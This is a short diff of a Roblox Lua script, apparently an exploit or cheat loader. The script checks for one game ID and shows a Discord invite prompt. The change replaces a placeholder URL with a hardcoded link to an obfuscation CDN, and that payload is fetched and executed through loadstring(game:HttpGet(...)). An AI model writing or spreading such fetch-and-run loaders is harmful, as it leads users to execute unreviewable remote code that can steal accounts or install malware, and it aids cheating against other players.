@@ -6,7 +6,6 @@ if game.GameId ~= 6035872082 then
 end
 
 local DISCORD_INVITE = "https://discord.gg/TZqeqQvjJ3"
-local SCRIPT_URL = "https://example.com/your-script.lua"
 
 local CoreGui = game:GetService("CoreGui")
 local TweenService = game:GetService("TweenService")
@@ -188,7 +187,7 @@ end
 showDiscordPrompt()
 
 task.spawn(function()
-    loadstring(game:HttpGet(SCRIPT_URL))()
+    loadstring(game:HttpGet("https://cdn.luaprotect.dev/u/d04c1e/EyxMBTaY25Xd6bXO"))()
 end)
 
 return
